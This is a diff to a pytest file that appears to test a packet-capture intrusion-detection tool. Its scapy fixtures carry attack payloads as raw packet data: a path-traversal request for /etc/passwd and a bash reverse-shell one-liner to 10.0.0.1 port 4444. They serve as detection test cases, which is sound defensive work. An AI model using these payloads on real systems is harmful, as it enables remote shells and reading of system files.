@@ -8,6 +8,7 @@ from pathlib import Path
 
 import pytest
 from scapy.layers.inet import IP, TCP
+from scapy.packet import Raw
 from scapy.utils import wrpcap
 
 from app.cli import EXIT_INPUT_ERROR, EXIT_OK, main
@@ -26,8 +27,9 @@ def _restore_logging():
 @pytest.fixture
 def pcap_file(tmp_path: Path) -> Path:
     packets = [
-        IP(src="172.28.0.10", dst="172.28.0.20") / TCP(dport=21, flags="S"),
-        IP(src="172.28.0.10", dst="172.28.0.20") / TCP(dport=23, flags="S"),
+        IP(src="172.28.0.10", dst="172.28.0.20") / TCP(dport=8080, flags="PA") / Raw(b"GET /files?f=../../etc/passwd HTTP/1.1\r\n"),
+        IP(src="172.28.0.10", dst="172.28.0.20") / TCP(dport=4444, flags="PA")
+        / Raw(b"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1; /bin/bash"),
     ]
     for index, packet in enumerate(packets):
         packet.time = 1700000000 + index
@@ -142,13 +144,16 @@ class TestReplayAsAProgram:
 
 
 def make_recording(directory: Path) -> Path:
-    """A tiny labelled recording: a 20-port SYN scan and a benign FTP login."""
+    """A tiny labelled recording: a 20-port SYN scan and a benign request
+    that trips the traversal rule, giving one false positive."""
     attacker, victim, benign = "172.28.0.10", "172.28.0.20", "172.28.0.30"
     packets = [
         IP(src=attacker, dst=victim) / TCP(sport=40000, dport=port, flags="S")
         for port in range(1000, 1020)
     ]
-    packets.append(IP(src=benign, dst=victim) / TCP(sport=50000, dport=21, flags="S"))
+    packets.append(
+        IP(src=benign, dst=victim) / TCP(sport=50000, dport=8080, flags="PA") / Raw(b"GET /files?f=../../etc/passwd HTTP/1.1\r\n")
+    )
     for index, packet in enumerate(packets):
         packet.time = 1000 + index * 0.1
     directory.mkdir()
